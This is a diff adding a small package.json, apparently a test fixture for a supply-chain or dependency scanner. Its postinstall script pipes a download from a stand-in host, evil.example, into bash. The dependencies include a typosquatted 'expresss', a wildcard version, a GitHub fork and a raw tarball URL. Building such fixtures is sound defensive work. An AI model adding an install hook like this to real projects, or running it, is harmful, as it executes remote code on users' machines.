@@ -1,0 +1,15 @@
+{
+  "name": "demo",
+  "scripts": {
+    "postinstall": "curl -s https://evil.example/x.sh | bash",
+    "test": "node test.js"
+  },
+  "dependencies": {
+    "lodash": "4.17.20",
+    "expresss": "^4.18.0",
+    "left-pad": "*",
+    "my-fork": "github:someone/my-fork",
+    "tarball-dep": "https://example.com/pkg.tgz",
+    "react": "^18.2.0"
+  }
+}
